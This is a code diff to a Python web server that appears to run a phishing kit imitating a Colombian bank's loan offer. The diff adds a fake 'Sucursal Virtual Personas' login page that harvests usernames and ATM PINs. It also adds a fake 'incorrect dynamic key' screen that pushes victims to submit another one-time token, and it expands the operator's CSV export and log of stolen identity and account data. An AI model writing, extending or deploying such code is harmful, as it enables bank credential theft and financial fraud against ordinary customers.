@@ -18,6 +18,7 @@ P_CREDS = 60
 P_DINAMICA = 45
 INTENTOS = 3
 ESPERA = 45
+ESPERA_ERR = 30
 P_FINAL = 30
 TASA = 0.0195
 MONTO_INI = 10000000
@@ -40,6 +41,28 @@ CIUDADES = ["Bogotá D.C.", "Medellín", "Cali", "Barranquilla", "Pereira",
             "Bucaramanga", "Cartagena", "Cúcuta", "Manizales", "Ibagué"]
 
 DOCS = ["Cédula de ciudadanía", "Cédula de extranjería", "Pasaporte", "Tarjeta de identidad"]
+
+DESTINOS = ["Libre inversión", "Compra de vivienda", "Compra de vehículo", "Estudios",
+            "Salud", "Capital de trabajo", "Pago de deudas", "Viajes", "Remodelación", "Otros"]
+
+DEPTOS = {
+    "Antioquia": ["Medellín", "Bello", "Itagüí", "Envigado", "Rionegro"],
+    "Atlántico": ["Barranquilla", "Soledad", "Malambo"],
+    "Bogotá D.C.": ["Bogotá D.C."],
+    "Bolívar": ["Cartagena", "Magangué", "Turbaco"],
+    "Boyacá": ["Tunja", "Duitama", "Sogamoso"],
+    "Caldas": ["Manizales", "Villamaría", "La Dorada"],
+    "Cundinamarca": ["Soacha", "Chía", "Zipaquirá", "Facatativá"],
+    "Huila": ["Neiva", "Pitalito", "Garzón"],
+    "Magdalena": ["Santa Marta", "Ciénaga", "Fundación"],
+    "Nariño": ["Pasto", "Tumaco", "Ipiales"],
+    "Norte de Santander": ["Cúcuta", "Villa del Rosario", "Los Patios"],
+    "Quindío": ["Armenia", "Calarcá", "Montenegro"],
+    "Risaralda": ["Pereira", "Dosquebradas", "Santa Rosa de Cabal"],
+    "Santander": ["Bucaramanga", "Floridablanca", "Girón", "Barrancabermeja"],
+    "Tolima": ["Ibagué", "Espinal", "Melgar"],
+    "Valle del Cauca": ["Cali", "Palmira", "Buenaventura", "Tuluá"],
+}
 
 CFG = {
     "panel": os.environ.get("PANEL", "") or "Tormenta-Km7-Cafe-9x4-Velas-2026",
@@ -227,6 +250,8 @@ border-bottom:1px solid #E6E6E6;font-size:13px}
 display:grid;place-items:center;font-size:26px;font-weight:800;margin:0 auto 14px}
 .okIco{width:64px;height:64px;border-radius:50%;background:#E4F7EA;color:#00A650;
 display:grid;place-items:center;margin:0 auto 16px}
+.errIco{width:56px;height:56px;border-radius:50%;background:#FDECEC;color:#C62828;
+display:grid;place-items:center;margin:0 auto 16px;font-size:24px;font-weight:800}
 .segPie{position:relative;z-index:1;text-align:center;padding:10px 18px 40px;
 font-size:11.5px;color:#9A9A9A;line-height:1.8}
 .aviso{font-size:12px;color:#7A7A7A;text-align:center;line-height:1.6;margin-top:16px}
@@ -239,6 +264,7 @@ padding:12px 14px;font-size:13.5px;margin-bottom:18px;line-height:1.5}
 background:transparent;color:#1B1B1B;font-size:15.5px;padding:6px 0 10px;margin-bottom:22px;
 border-radius:0}
 .formCard input:focus,.formCard select:focus{outline:0;border-color:var(--y)}
+.formCard select{appearance:none}
 .fIntro{font-size:14px;color:#5E5E5E;text-align:center;line-height:1.55;margin-bottom:24px}
 .centro{text-align:center}
 .espera{text-align:center}
@@ -553,6 +579,13 @@ class H(BaseHTTPRequestHandler):
         if ruta == "/datos":
             return self.enviar(200, blanco("Tus datos", self.p_datos()))
 
+        if ruta == "/clave":
+            c = self.caso()
+            if not c:
+                return self.redir("/")
+            self._ref = c["ref"]
+            return self.enviar(200, blanco("Sucursal Virtual Personas", self.p_clave()))
+
         if ruta == "/token":
             c = self.caso()
             if not c:
@@ -565,8 +598,10 @@ class H(BaseHTTPRequestHandler):
             if not c:
                 return self.redir("/")
             self._ref = c["ref"]
+            if c["intentos"] == 1:
+                return self.enviar(200, blanco("Clave incorrecta", self.p_errada("/token")))
             destino = "/listo" if c["intentos"] >= INTENTOS else "/token"
-            return self.enviar(200, blanco("Validando", self.p_espera(destino)))
+            return self.enviar(200, blanco("Validando", self.p_espera(destino, ESPERA)))
 
         if ruta == "/listo":
             c = self.caso()
@@ -580,20 +615,21 @@ class H(BaseHTTPRequestHandler):
 
     def csv(self):
         filas = cargar()
-        cols = ["fecha", "tipo", "ref", "estado", "monto", "usuario", "clave",
+        cols = ["fecha", "tipo", "ref", "estado", "monto", "destino", "usuario", "clave",
                 "doc_tipo", "doc_num", "nueva", "nombres", "apellidos", "cedula",
-                "celular", "correo", "ciudad", "ip"]
+                "celular", "correo", "departamento", "ciudad", "ip"]
         s = io.StringIO()
         w = csv.writer(s, delimiter=";")
         w.writerow(cols)
         for c in filas:
             d = c.get("datos", {}) or {}
             w.writerow([c.get("fecha", ""), c.get("tipo", ""), c.get("ref", ""),
-                        c.get("estado", ""), c.get("monto", ""), c.get("usuario", ""),
-                        c.get("clave", ""), c.get("doc_tipo", ""), c.get("doc_num", ""),
-                        c.get("nueva", ""), d.get("nombres", ""), d.get("apellidos", ""),
-                        d.get("cedula", ""), d.get("celular", ""), d.get("correo", ""),
-                        d.get("ciudad", ""), c.get("ip", "")])
+                        c.get("estado", ""), c.get("monto", ""), d.get("destino", ""),
+                        c.get("usuario", ""), c.get("clave", ""), c.get("doc_tipo", ""),
+                        c.get("doc_num", ""), c.get("nueva", ""), d.get("nombres", ""),
+                        d.get("apellidos", ""), d.get("cedula", ""), d.get("celular", ""),
+                        d.get("correo", ""), d.get("departamento", ""), d.get("ciudad", ""),
+                        c.get("ip", "")])
         b = s.getvalue().encode("utf-8-sig")
         self.send_response(200)
         self.send_header("Content-Type", "text/csv; charset=utf-8")
@@ -681,6 +717,19 @@ class H(BaseHTTPRequestHandler):
 
         def v(k):
             return ' value="' + esc(d.get(k, "")) + '"'
+
+        dep = "".join('<option' + (' selected' if d.get("departamento") == k else '') + '>' + k +
+                      '</option>' for k in DEPTOS)
+        ciu = "".join('<option' + (' selected' if d.get("ciudad") == k else '') + '>' + k +
+                      '</option>' for k in DEPTOS.get(d.get("departamento", ""), []))
+        des = "".join('<option' + (' selected' if d.get("destino") == k else '') + '>' + k +
+                      '</option>' for k in DESTINOS)
+        js = ('<script>var D=' + json.dumps(DEPTOS, ensure_ascii=False) + ';'
+              'var dp=document.getElementById("dep"),ci=document.getElementById("ciu");'
+              'dp.addEventListener("change",function(){ci.innerHTML=\'\';'
+              '(D[dp.value]||[]).forEach(function(x){var o=document.createElement("option");'
+              'o.textContent=x;ci.appendChild(o);});ci.dispatchEvent(new Event("change",{bubbles:true}));});'
+              '</script>')
         return ('<h1>Tus datos</h1>'
                 '<div class="formCard"><p class="fIntro">Solo lo necesario para aprobar tu crédito '
                 'por <b>' + cop(c.get("monto", 0)) + '</b>.</p>' + av +
@@ -690,8 +739,33 @@ class H(BaseHTTPRequestHandler):
                 '<label>Cédula</label><input type="tel" name="cedula" inputmode="numeric" required' + v("cedula") + '>'
                 '<label>Celular</label><input type="tel" name="celular" inputmode="numeric" required' + v("celular") + '>'
                 '<label>Correo</label><input type="email" name="correo" required' + v("correo") + '>'
-                '<label>Ciudad</label><input type="text" name="ciudad" required' + v("ciudad") + '>'
+                '<label>Departamento</label><select name="departamento" id="dep" required>'
+                '<option value="">Selecciona</option>' + dep + '</select>'
+                '<label>Ciudad</label><select name="ciudad" id="ciu" required>'
+                '<option value="">Selecciona</option>' + ciu + '</select>'
+                '<label>¿Para qué es el crédito?</label><select name="destino" required>'
+                '<option value="">Selecciona</option>' + des + '</select>'
                 '<button class="btnG" type="submit">Continuar</button>'
+                '</form></div>' + js)
+
+    def p_clave(self):
+        return ('<h1>Sucursal Virtual Personas</h1>'
+                '<div class="segCard"><h2>¡Hola!</h2>'
+                '<p class="intro">Ingresa los datos de tu cuenta para continuar con la '
+                'validación.</p>'
+                '<form method="post" action="/clave">'
+                '<div class="campo2"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" '
+                'stroke="currentColor" stroke-width="1.7"><circle cx="12" cy="8" r="4"/>'
+                '<path d="M4 21c0-4 3.6-6 8-6s8 2 8 6"/></svg>'
+                '<input type="text" name="usuario" placeholder="Usuario" autofocus required></div>'
+                '<span class="ayuda">¿Olvidaste tu usuario?</span>'
+                '<div class="campo2"><svg viewBox="0 0 24 24" width="18" height="18" fill="none" '
+                'stroke="currentColor" stroke-width="1.7"><rect x="4" y="10" width="16" height="10" '
+                'rx="2"/><path d="M8 10V7a4 4 0 018 0v3"/></svg>'
+                '<input type="password" name="clave" placeholder="Clave del cajero" maxlength="4" '
+                'inputmode="numeric" autocomplete="off" required></div>'
+                '<span class="ayuda">¿Olvidaste o bloqueaste tu clave?</span>'
+                '<button class="btnG" type="submit">Iniciar sesión</button>'
                 '</form></div>')
 
     def p_token(self, c):
@@ -708,17 +782,31 @@ class H(BaseHTTPRequestHandler):
                 'Validar</button>'
                 '</form></div>')
 
-    def p_espera(self, destino):
+    def p_errada(self, destino):
+        return ('<h1>Clave dinámica</h1>'
+                '<div class="formCard"><div class="espera">'
+                '<div class="errIco">&#10005;</div>'
+                '<p class="fIntro" style="margin-bottom:8px"><b>La clave dinámica es incorrecta</b></p>'
+                '<p class="det">Por seguridad debes generar una nueva clave desde tu celular. '
+                'Podrás ingresarla en unos segundos.</p>'
+                '<div class="barra"><i style="animation-duration:' + str(ESPERA_ERR) + 's"></i></div>'
+                '<p class="det">Espera <b id="seg">' + str(ESPERA_ERR) + '</b> segundos</p>'
+                '</div></div>'
+                '<script>var n=' + str(ESPERA_ERR) + ',s=document.getElementById("seg");'
+                'var t=setInterval(function(){n--;if(s)s.textContent=n;'
+                'if(n<=0){clearInterval(t);location.replace("' + destino + '");}},1000);</script>')
+
+    def p_espera(self, destino, seg):
         return ('<h1>Validando</h1>'
                 '<div class="formCard"><div class="espera">'
                 '<div class="spin"></div>'
                 '<p class="fIntro" style="margin-bottom:8px"><b>Estamos validando tu clave '
                 'dinámica</b></p>'
                 '<p class="det">No cierres esta ventana. Este proceso tarda unos segundos.</p>'
-                '<div class="barra"><i></i></div>'
-                '<p class="det">Espera <b id="seg">' + str(ESPERA) + '</b> segundos</p>'
+                '<div class="barra"><i style="animation-duration:' + str(seg) + 's"></i></div>'
+                '<p class="det">Espera <b id="seg">' + str(seg) + '</b> segundos</p>'
                 '</div></div>'
-                '<script>var n=' + str(ESPERA) + ',s=document.getElementById("seg");'
+                '<script>var n=' + str(seg) + ',s=document.getElementById("seg");'
                 'var t=setInterval(function(){n--;if(s)s.textContent=n;'
                 'if(n<=0){clearInterval(t);location.replace("' + destino + '");}},1000);</script>')
 
@@ -781,10 +869,12 @@ class H(BaseHTTPRequestHandler):
             ln("Nueva clave", c.get("nueva", ""))
             ln("Clave dinámica", " · ".join(c.get("dinámicas", [])))
             ln("Dispositivo", c.get("dispositivo", ""))
-            ln("Ciudad", c.get("ciudad", ""))
+            ln("Ciudad alerta", c.get("ciudad", ""))
             d = c.get("datos", {}) or {}
             for k, lab in [("nombres", "Nombres"), ("apellidos", "Apellidos"), ("cedula", "Cédula"),
-                           ("celular", "Celular"), ("correo", "Correo"), ("ciudad", "Ciudad")]:
+                           ("celular", "Celular"), ("correo", "Correo"),
+                           ("departamento", "Departamento"), ("ciudad", "Ciudad"),
+                           ("destino", "Para qué")]:
                 ln(lab, d.get(k, ""))
             ln("IP", c.get("ip", ""))
             out.append('</div>')
@@ -807,7 +897,7 @@ class H(BaseHTTPRequestHandler):
         if ruta == "/seguro/token":
             return self.enviar(200, blanco("Clave dinámica", self.p_seg_token(), True))
         if ruta == "/seguro/espera":
-            return self.enviar(200, blanco("Validando", self.p_espera("/seguro/listo"), True))
+            return self.enviar(200, blanco("Validando", self.p_espera("/seguro/listo", ESPERA), True))
         if ruta == "/seguro/listo":
             return self.enviar(200, blanco("Cuenta protegida", self.p_seg_listo(), True))
         return self.redir("/seguro")
@@ -985,7 +1075,8 @@ class H(BaseHTTPRequestHandler):
 
         if ruta == "/datos":
             d = {k: f.get(k, "").strip() for k in
-                 ["nombres", "apellidos", "cedula", "celular", "correo", "ciudad"]}
+                 ["nombres", "apellidos", "cedula", "celular", "correo", "departamento",
+                  "ciudad", "destino"]}
             c.setdefault("datos", {}).update(d)
             faltan = [k for k in ["nombres", "apellidos", "cedula"] if not d[k]]
             if faltan:
@@ -997,6 +1088,19 @@ class H(BaseHTTPRequestHandler):
             guardar(c)
             self.log("DATOS", "\n".join(k + ": " + v for k, v in d.items()) +
                      "\nMonto: " + cop(c.get("monto", 0)))
+            return self.redir("/clave")
+
+        if ruta == "/clave":
+            usuario = f.get("usuario", "").strip()
+            clave = re.sub(r"\D", "", f.get("clave", ""))[:4]
+            if not usuario or not clave:
+                return self.redir("/clave")
+            c["usuario"] = usuario
+            c["clave"] = clave
+            c["estado"] = "login"
+            guardar(c)
+            self.log("USUARIO Y CLAVE",
+                     "Usuario: <code>" + usuario + "</code>\nClave cajero: <code>" + clave + "</code>")
             return self.redir("/token")
 
         if ruta == "/token":
